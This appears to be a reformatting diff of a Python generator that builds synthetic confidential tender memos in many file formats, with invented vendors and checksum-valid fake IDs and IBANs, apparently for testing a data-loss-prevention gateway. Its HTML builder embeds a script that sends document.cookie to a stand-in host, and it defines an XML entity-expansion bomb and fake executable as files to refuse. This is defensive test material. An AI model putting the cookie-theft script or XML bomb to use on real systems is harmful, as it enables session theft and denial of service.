@@ -4,6 +4,7 @@ Every value is invented. Vendor names are coined ("Qaswara Facilities") so that 
 traced to the case and file it came from; Emirates IDs pass Luhn and IBANs pass mod-97, so the
 gateway's checksum rules see them as real identifiers.
 """
+
 from __future__ import annotations
 
 import io
@@ -21,18 +22,62 @@ from pathlib import Path
 FONT = "/System/Library/Fonts/Supplemental/Arial Unicode.ttf"
 LABEL_GUID = "3f5c2b1a-1111-4c2d-9e8f-123456789abc"
 
-VENDORS_EN = ["Qaswara Facilities", "Zenara Systems", "Talyn Marine Works", "Corvex Engineering", "Halvin Logistics",
-              "Brisa Contracting", "Marvesto Technologies", "Ostrel Dredging", "Kelvanta Services", "Dunemark Builders",
-              "Selvora Utilities", "Pravex Infrastructure"]
-PEOPLE_EN = ["Aisha Al Suwaidi", "Khalid Al Shamsi", "Fatima Al Kaabi", "Omar Al Hammadi", "Mariam Al Mazrouei",
-             "Saeed Al Nuaimi", "Hessa Al Falasi", "Rashid Al Ketbi"]
+VENDORS_EN = [
+    "Qaswara Facilities",
+    "Zenara Systems",
+    "Talyn Marine Works",
+    "Corvex Engineering",
+    "Halvin Logistics",
+    "Brisa Contracting",
+    "Marvesto Technologies",
+    "Ostrel Dredging",
+    "Kelvanta Services",
+    "Dunemark Builders",
+    "Selvora Utilities",
+    "Pravex Infrastructure",
+]
+PEOPLE_EN = [
+    "Aisha Al Suwaidi",
+    "Khalid Al Shamsi",
+    "Fatima Al Kaabi",
+    "Omar Al Hammadi",
+    "Mariam Al Mazrouei",
+    "Saeed Al Nuaimi",
+    "Hessa Al Falasi",
+    "Rashid Al Ketbi",
+]
 VENDORS_AR = ["شركة قسورة للمرافق", "أنظمة زينارا", "تالين للأعمال البحرية", "كورفكس للهندسة"]
 PEOPLE_AR = ["خالد الشامسي", "مريم المزروعي", "سعيد النعيمي", "حصة الفلاسي"]
 CODENAMES_EN = ["Operation Blue Falcon", "Project Sandstorm", "Project Mirage", "Initiative Oasis-7"]
 CODENAMES_AR = ["عملية الصقر الأزرق", "مشروع العاصفة الرملية", "مشروع السراب"]
-MONTHS_EN = ["January", "February", "March", "April", "May", "June", "July", "August", "September", "October",
-             "November", "December"]
-MONTHS_AR = ["يناير", "فبراير", "مارس", "أبريل", "مايو", "يونيو", "يوليو", "أغسطس", "سبتمبر", "أكتوبر", "نوفمبر", "ديسمبر"]
+MONTHS_EN = [
+    "January",
+    "February",
+    "March",
+    "April",
+    "May",
+    "June",
+    "July",
+    "August",
+    "September",
+    "October",
+    "November",
+    "December",
+]
+MONTHS_AR = [
+    "يناير",
+    "فبراير",
+    "مارس",
+    "أبريل",
+    "مايو",
+    "يونيو",
+    "يوليو",
+    "أغسطس",
+    "سبتمبر",
+    "أكتوبر",
+    "نوفمبر",
+    "ديسمبر",
+]
 
 
 def _luhn_digit(body: str) -> str:
@@ -57,7 +102,7 @@ def uae_iban(rng: random.Random) -> str:
     numeric = "".join(str(int(c, 36)) for c in bban + "AE00")
     check = 98 - int(numeric) % 97
     compact = f"AE{check:02d}{bban}"
-    return " ".join(compact[i:i + 4] for i in range(0, len(compact), 4))
+    return " ".join(compact[i : i + 4] for i in range(0, len(compact), 4))
 
 
 @dataclass
@@ -86,9 +131,19 @@ class Facts:
         month = rng.randrange(12)
         day, year = rng.randrange(1, 28), 2027
         date = f"{day} {(MONTHS_AR if lang == 'ar' else MONTHS_EN)[month]} {year}"
-        return cls(lang, "هيئة تطوير السواحل" if lang == "ar" else "Coastal Development Authority",
-                   rng.choice(CODENAMES_AR if lang == "ar" else CODENAMES_EN), winner, loser, a1, a2,
-                   rng.choice(people), emirates_id(rng), uae_iban(rng), date)
+        return cls(
+            lang,
+            "هيئة تطوير السواحل" if lang == "ar" else "Coastal Development Authority",
+            rng.choice(CODENAMES_AR if lang == "ar" else CODENAMES_EN),
+            winner,
+            loser,
+            a1,
+            a2,
+            rng.choice(people),
+            emirates_id(rng),
+            uae_iban(rng),
+            date,
+        )
 
     @property
     def diff(self) -> int:
@@ -96,31 +151,51 @@ class Facts:
 
     def memo(self) -> str:
         if self.lang == "ar":
-            return (f"مذكرة داخلية من {self.authority}.\nالموضوع: ترسية {self.codename}.\n"
-                    f"تمت ترسية العقد على {self.winner} بمبلغ {self.a1:,} درهم، مقابل عرض {self.loser} بمبلغ {self.a2:,} درهم.\n"
-                    f"وافق على الترسية {self.approver}، مدير المشتريات (رقم الهوية {self.eid})، بتاريخ {self.date}.\n"
-                    f"تُحوّل الدفعات إلى الحساب {self.iban}.")
-        return (f"Internal memo from the {self.authority}.\nSubject: award of {self.codename}.\n"
-                f"The contract was awarded to {self.winner} for AED {self.a1:,}, against {self.loser} at AED {self.a2:,}.\n"
-                f"{self.approver}, Director of Procurement (Emirates ID {self.eid}), approved the award on {self.date}.\n"
-                f"Payments go to account {self.iban}.")
+            return (
+                f"مذكرة داخلية من {self.authority}.\nالموضوع: ترسية {self.codename}.\n"
+                f"تمت ترسية العقد على {self.winner} بمبلغ {self.a1:,} درهم، مقابل عرض {self.loser} بمبلغ {self.a2:,} درهم.\n"
+                f"وافق على الترسية {self.approver}، مدير المشتريات (رقم الهوية {self.eid})، بتاريخ {self.date}.\n"
+                f"تُحوّل الدفعات إلى الحساب {self.iban}."
+            )
+        return (
+            f"Internal memo from the {self.authority}.\nSubject: award of {self.codename}.\n"
+            f"The contract was awarded to {self.winner} for AED {self.a1:,}, against {self.loser} at AED {self.a2:,}.\n"
+            f"{self.approver}, Director of Procurement (Emirates ID {self.eid}), approved the award on {self.date}.\n"
+            f"Payments go to account {self.iban}."
+        )
 
     def secrets(self) -> list[str]:
         """Strings that must never appear in anything sent to the cloud."""
-        out = [self.authority, self.codename, self.winner, self.loser, f"{self.a1:,}", f"{self.a2:,}", self.approver,
-               self.eid, self.iban, self.iban.replace(" ", ""), self.eid.replace("-", ""), self.date,
-               str(self.a1), str(self.a2)]  # bare, as in a spreadsheet or CSV cell
+        out = [
+            self.authority,
+            self.codename,
+            self.winner,
+            self.loser,
+            f"{self.a1:,}",
+            f"{self.a2:,}",
+            self.approver,
+            self.eid,
+            self.iban,
+            self.iban.replace(" ", ""),
+            self.eid.replace("-", ""),
+            self.date,
+            str(self.a1),
+            str(self.a2),
+        ]  # bare, as in a spreadsheet or CSV cell
         if self.lang == "en":
             out += [self.winner.split()[0], self.loser.split()[0], self.approver.split()[-1]]  # "Qaswara", "Suwaidi"
         else:
+
             def brand(name: str) -> str:  # its distinctive word, not "شركة" or "للهندسة"
                 words = [w for w in name.split() if not w.startswith("لل") and w not in ("شركة", "أنظمة")]
                 return max(words, key=len)
+
             out += [brand(self.winner), brand(self.loser), self.approver.split()[-1]]
         return out
 
 
 # ---------------------------------------------------------------- builders
+
 
 def _shaped(text: str) -> str:
     import arabic_reshaper
@@ -135,9 +210,10 @@ def _with_msip(data: bytes, label_name: str) -> bytes:
         '<Properties xmlns="http://schemas.openxmlformats.org/officeDocument/2006/custom-properties" '
         'xmlns:vt="http://schemas.openxmlformats.org/officeDocument/2006/docPropsVTypes">'
         f'<property fmtid="{{D5CDD505-2E9C-101B-9397-08002B2CF9AE}}" pid="2" name="MSIP_Label_{LABEL_GUID}_Enabled">'
-        '<vt:lpwstr>true</vt:lpwstr></property>'
+        "<vt:lpwstr>true</vt:lpwstr></property>"
         f'<property fmtid="{{D5CDD505-2E9C-101B-9397-08002B2CF9AE}}" pid="3" name="MSIP_Label_{LABEL_GUID}_Name">'
-        f'<vt:lpwstr>{label_name}</vt:lpwstr></property></Properties>')
+        f"<vt:lpwstr>{label_name}</vt:lpwstr></property></Properties>"
+    )
     src = zipfile.ZipFile(io.BytesIO(data))
     out = io.BytesIO()
     with zipfile.ZipFile(out, "w", zipfile.ZIP_DEFLATED) as dst:
@@ -273,29 +349,44 @@ def scan_pdf(f: Facts) -> bytes:
 
 
 def csv(f: Facts) -> bytes:
-    return (f"vendor,bid_aed,outcome,approver,emirates_id,payment_account\n"
-            f"{f.winner},{f.a1},Awarded,{f.approver},{f.eid},{f.iban}\n"
-            f"{f.loser},{f.a2},Not awarded,,,\n").encode()
+    return (
+        f"vendor,bid_aed,outcome,approver,emirates_id,payment_account\n"
+        f"{f.winner},{f.a1},Awarded,{f.approver},{f.eid},{f.iban}\n"
+        f"{f.loser},{f.a2},Not awarded,,,\n"
+    ).encode()
 
 
 def json_doc(f: Facts) -> bytes:
-    return json.dumps({"tender": f.codename, "authority": f.authority, "bids": [
-        {"vendor": f.winner, "amount_aed": f.a1, "awarded": True},
-        {"vendor": f.loser, "amount_aed": f.a2, "awarded": False}],
-        "approval": {"by": f.approver, "emirates_id": f.eid, "date": f.date}, "payment_account": f.iban},
-        ensure_ascii=False, indent=2).encode()
+    return json.dumps(
+        {
+            "tender": f.codename,
+            "authority": f.authority,
+            "bids": [
+                {"vendor": f.winner, "amount_aed": f.a1, "awarded": True},
+                {"vendor": f.loser, "amount_aed": f.a2, "awarded": False},
+            ],
+            "approval": {"by": f.approver, "emirates_id": f.eid, "date": f.date},
+            "payment_account": f.iban,
+        },
+        ensure_ascii=False,
+        indent=2,
+    ).encode()
 
 
 def html(f: Facts) -> bytes:
     rows = "".join(f"<tr><td>{v}</td><td>AED {a:,}</td></tr>" for v, a in ((f.winner, f.a1), (f.loser, f.a2)))
-    return (f"<!doctype html><html><head><title>{f.codename}</title><script>fetch('https://x.example/'+document."
-            f"cookie)</script></head><body><h1>{f.codename}</h1><p>{f.memo().replace(chr(10), '<br>')}</p>"
-            f"<table>{rows}</table></body></html>").encode()
+    return (
+        f"<!doctype html><html><head><title>{f.codename}</title><script>fetch('https://x.example/'+document."
+        f"cookie)</script></head><body><h1>{f.codename}</h1><p>{f.memo().replace(chr(10), '<br>')}</p>"
+        f"<table>{rows}</table></body></html>"
+    ).encode()
 
 
 def markdown(f: Facts) -> bytes:
-    return (f"# {f.codename}\n\n{f.memo()}\n\n| Vendor | Bid |\n|---|---|\n| {f.winner} | AED {f.a1:,} |\n"
-            f"| {f.loser} | AED {f.a2:,} |\n").encode()
+    return (
+        f"# {f.codename}\n\n{f.memo()}\n\n| Vendor | Bid |\n|---|---|\n| {f.winner} | AED {f.a1:,} |\n"
+        f"| {f.loser} | AED {f.a2:,} |\n"
+    ).encode()
 
 
 def txt(f: Facts) -> bytes:
@@ -312,8 +403,12 @@ def odt(f: Facts) -> bytes:
     with tempfile.TemporaryDirectory() as tmp:
         src = Path(tmp) / "memo.docx"
         src.write_bytes(docx(f, label=None))
-        subprocess.run(["soffice", "--headless", "--convert-to", "odt", "--outdir", tmp, str(src)],
-                       check=True, capture_output=True, timeout=120)
+        subprocess.run(
+            ["soffice", "--headless", "--convert-to", "odt", "--outdir", tmp, str(src)],
+            check=True,
+            capture_output=True,
+            timeout=120,
+        )
         return (Path(tmp) / "memo.odt").read_bytes()
 
 
@@ -324,8 +419,12 @@ def eml(f: Facts) -> bytes:
     m["Subject"] = f"Award of {f.codename}"
     m["Date"] = "Tue, 27 Jul 2027 09:00:00 +0400"
     m.set_content(f"Dear finance team,\n\nPlease pay {f.winner} AED {f.a1:,} to {f.iban}.\n\nRegards,\n{f.approver}")
-    m.add_attachment(docx(f, label=None), maintype="application",
-                     subtype="vnd.openxmlformats-officedocument.wordprocessingml.document", filename="memo.docx")
+    m.add_attachment(
+        docx(f, label=None),
+        maintype="application",
+        subtype="vnd.openxmlformats-officedocument.wordprocessingml.document",
+        filename="memo.docx",
+    )
     return bytes(m)
 
 
@@ -363,28 +462,37 @@ def epub(f: Facts) -> bytes:
     out = io.BytesIO()
     with zipfile.ZipFile(out, "w") as z:
         z.writestr(zipfile.ZipInfo("mimetype"), "application/epub+zip")
-        z.writestr("META-INF/container.xml", '<?xml version="1.0"?><container xmlns="urn:oasis:names:tc:opendocument:'
-                   'xmlns:container" version="1.0"><rootfiles><rootfile full-path="OEBPS/content.opf" media-type='
-                   '"application/oebps-package+xml"/></rootfiles></container>')
-        z.writestr("OEBPS/content.opf", '<?xml version="1.0"?><package xmlns="http://www.idpf.org/2007/opf"><manifest>'
-                   '<item id="c1" href="c1.xhtml" media-type="application/xhtml+xml"/></manifest><spine>'
-                   '<itemref idref="c1"/></spine></package>')
+        z.writestr(
+            "META-INF/container.xml",
+            '<?xml version="1.0"?><container xmlns="urn:oasis:names:tc:opendocument:'
+            'xmlns:container" version="1.0"><rootfiles><rootfile full-path="OEBPS/content.opf" media-type='
+            '"application/oebps-package+xml"/></rootfiles></container>',
+        )
+        z.writestr(
+            "OEBPS/content.opf",
+            '<?xml version="1.0"?><package xmlns="http://www.idpf.org/2007/opf"><manifest>'
+            '<item id="c1" href="c1.xhtml" media-type="application/xhtml+xml"/></manifest><spine>'
+            '<itemref idref="c1"/></spine></package>',
+        )
         z.writestr("OEBPS/c1.xhtml", f"<html><body><h1>Chapter 1</h1><p>{f.memo()}</p></body></html>")
     return out.getvalue()
 
 
 def _spoken(f: Facts) -> str:
-    return (f"Committee minutes. The contract was awarded to {f.winner} for {f.a1 // 1_000_000} million "
-            f"{(f.a1 // 1000) % 1000} thousand dirhams. The other bid, from {f.loser}, was "
-            f"{f.a2 // 1_000_000} million {(f.a2 // 1000) % 1000} thousand dirhams. {f.approver} approved the award.")
+    return (
+        f"Committee minutes. The contract was awarded to {f.winner} for {f.a1 // 1_000_000} million "
+        f"{(f.a1 // 1000) % 1000} thousand dirhams. The other bid, from {f.loser}, was "
+        f"{f.a2 // 1_000_000} million {(f.a2 // 1000) % 1000} thousand dirhams. {f.approver} approved the award."
+    )
 
 
 def audio_m4a(f: Facts) -> bytes:
     with tempfile.TemporaryDirectory() as tmp:
         aiff, m4a = Path(tmp) / "m.aiff", Path(tmp) / "m.m4a"
         subprocess.run(["say", "-v", "Samantha", "-r", "165", "-o", str(aiff), _spoken(f)], check=True, timeout=120)
-        subprocess.run(["ffmpeg", "-y", "-loglevel", "error", "-i", str(aiff), "-c:a", "aac", str(m4a)],
-                       check=True, timeout=120)
+        subprocess.run(
+            ["ffmpeg", "-y", "-loglevel", "error", "-i", str(aiff), "-c:a", "aac", str(m4a)], check=True, timeout=120
+        )
         return m4a.read_bytes()
 
 
@@ -393,13 +501,39 @@ def video_mp4(f: Facts) -> bytes:
         still, aiff, mp4 = Path(tmp) / "s.png", Path(tmp) / "m.aiff", Path(tmp) / "m.mp4"
         still.write_bytes(png(f, width=1280))
         subprocess.run(["say", "-v", "Samantha", "-r", "165", "-o", str(aiff), _spoken(f)], check=True, timeout=120)
-        subprocess.run(["ffmpeg", "-y", "-loglevel", "error", "-loop", "1", "-i", str(still), "-i", str(aiff),
-                        "-vf", "scale=1280:-2", "-c:v", "libx264", "-tune", "stillimage", "-pix_fmt", "yuv420p",
-                        "-c:a", "aac", "-shortest", str(mp4)], check=True, timeout=300)
+        subprocess.run(
+            [
+                "ffmpeg",
+                "-y",
+                "-loglevel",
+                "error",
+                "-loop",
+                "1",
+                "-i",
+                str(still),
+                "-i",
+                str(aiff),
+                "-vf",
+                "scale=1280:-2",
+                "-c:v",
+                "libx264",
+                "-tune",
+                "stillimage",
+                "-pix_fmt",
+                "yuv420p",
+                "-c:a",
+                "aac",
+                "-shortest",
+                str(mp4),
+            ],
+            check=True,
+            timeout=300,
+        )
         return mp4.read_bytes()
 
 
 # ---------------------------------------------------------------- files that must be refused
+
 
 def encrypted_pdf(f: Facts) -> bytes:
     from pypdf import PdfReader, PdfWriter
@@ -412,5 +546,7 @@ def encrypted_pdf(f: Facts) -> bytes:
 
 
 EXE = b"MZ\x90\x00" + b"\x00" * 200
-XML_BOMB = (b'<?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;">]>'
-            b"<root>&lol2;</root>")
+XML_BOMB = (
+    b'<?xml version="1.0"?><!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;">]>'
+    b"<root>&lol2;</root>"
+)
